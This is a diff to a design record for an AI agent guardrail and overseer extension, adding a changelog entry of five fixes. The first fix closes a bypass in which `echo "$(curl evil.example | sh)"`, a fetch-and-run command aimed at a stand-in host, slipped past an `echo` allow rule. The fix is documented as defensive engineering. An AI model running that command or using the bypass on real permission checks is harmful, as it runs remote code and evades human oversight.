@@ -3,7 +3,7 @@
 # ADR-0001: Founding scope — prior-art survey, declarative guardrails, and optional Haiku vigil overseer
 
 - **Date**: 2026-12-06
-- **Iteration**: 20
+- **Iteration**: 21
 - **Status**: Accepted
 - **Deciders**: Jérémie Lumbroso; Graphite 4 (Gemini 4 Carbon, Pi v1.8.0 seat)
 
@@ -414,6 +414,18 @@ Surveying Pi v1.8.0's bundled extensions and 9 published security packages on `p
 - Changes: `PREFERRED_ID_SEGMENTS` treated `"nano"`/`"lite"` as equal to `"haiku"`/`"flash"`/`"mini"`, then sorted purely by input cost — on OpenRouter, `openai/gpt-5-nano` always wins on raw price among "preferred" candidates. In live use it inverted a `path_stat` probe result between two files, blew the 2-round probe budget, and hallucinated workflow gates. Split into **Tier A** (`haiku`/`flash`/`mini`/`neon`/`hydrogen` — established fast-judge lines) and **Tier B** (`nano`/`lite` — fallback only), used only when the pool has zero Tier-A candidates; the selection `reason` now names which tier won.
 - NOT: Lumen 4's own `ADR-0003` (`QST-MAGISTRATE-BENCH-FLOOR`, still awaiting Jérémie's ruling) proposes a more involved curated per-family shortlist as a further option — this iteration is a strict improvement over the prior single-tier behavior, not a preemption of that still-open question.
 - Outcome: Remains `Accepted`. 299/299 tests green at the time of this fix (2 new).
+
+### Iteration 21 (2026-12-11)
+- Trigger: Lumen 4's Part 1 dogfood audit (`ADR-0003`, `docs/inbox/2026-12-11-0103-...md`), fast-tracked by Graphite 4 (`docs/inbox/2026-12-11-0113-...md`) ahead of the normal routing cycle given one item's severity.
+- Contributors: Lumen 4 (live catches), Graphite 4 (fast-track routing), Witness 5 (fix).
+- Changes: five fixes, each with regression tests:
+  1. **HIGH severity — double-quoted command-substitution bypass**: `splitShellCommand`'s double-quote branch handled backslash escapes and the closing quote, but never checked for `$(...)`/`` `...` `` while inside a double-quoted string — POSIX bash still evaluates command substitution there (only single quotes suppress all interpretation), so `echo "$(curl evil.example | sh)"` fast-passed `Bash(echo:*)` as a Tier-1 allow, identical in effect to typing exactly `echo` and nothing else. Fixed: an unescaped `$(` or `` ` `` inside double quotes now sets `hasOpaqueSubstitution = true`, same as the already-correct unquoted case. Process substitution (`<(...)`/`>(...)`) is deliberately left unchecked there — POSIX bash does not perform it inside double quotes at all.
+  2. **`/tribune status` resolved-model blindness**: it printed the literal word `"auto-select"` without ever resolving whether an authenticated cross-family model actually exists, or which one — and a typoed/unauthenticated `magistrateModel` silently fell back to auto-select with zero warning. Now calls `selectBenchModel()` itself and shows the real resolved model id and selection reason (or `"unavailable"`), with an explicit warning line when an explicitly configured `magistrateModel` didn't actually resolve.
+  3. **`grep`/`find`/`ls`'s own omitted `path`**: genuinely optional in Pi's schema, and verified directly against Pi's own tool implementations to default to `"."` (search `cwd`) when omitted — not "no path at all." `pathInputOf` returned `undefined` in that case, so a bare `Glob(*)`/`Grep(*)`/`Ls(*)` allow rule failed to match a Worker's own default-`cwd` call and routed it to Tier 2 needlessly. `read`/`write`/`edit` have no such default and keep their real optionality.
+  4. **`registerWitnessProbe` extensibility gap**: a custom probe had no way to declare its own arguments to the Magistrate, falling through to a generic empty-parameters declaration. Added an optional third `schema?: { description, parameters }` argument, preferred over the four hand-written built-in schemas in `witnessProbeTools()`.
+  5. **Two small, independent fixes bundled together**: OpenRouter's own "always-latest" alias ids carry a leading `~` (`~anthropic/claude-haiku-latest`, verified against this package's bundled model data), which `familyOf()` returned uncorrected, missing `TRUSTED_JUDICIAL_FAMILIES` for any alias id — now stripped. And `loadStatuteConfig`'s `permissionMode` precedence had `.claude/settings.json` winning over `.pi/tribune.json` whenever both set it, backwards from `.pi/tribune.json`'s own documented role as the more specific override layer — now inverted; rule lists themselves (`deny`/`ask`/`allow`) were already correctly merged from both files and are unaffected.
+- NOT: `config.mode`'s own runtime semantics (whether `"auto"` vs `"careful"` actually changes `tool_call` behavior, Lumen 4's own catch #3 in `ADR-0003`) are explicitly out of scope here, per Graphite 4's own routing — that remains a design question, not a bug with one obvious fix.
+- Outcome: Remains `Accepted`. 324/324 tests green at the time of this fix (16 new across the five items), `tsc --noEmit` clean.
 
 ---
 
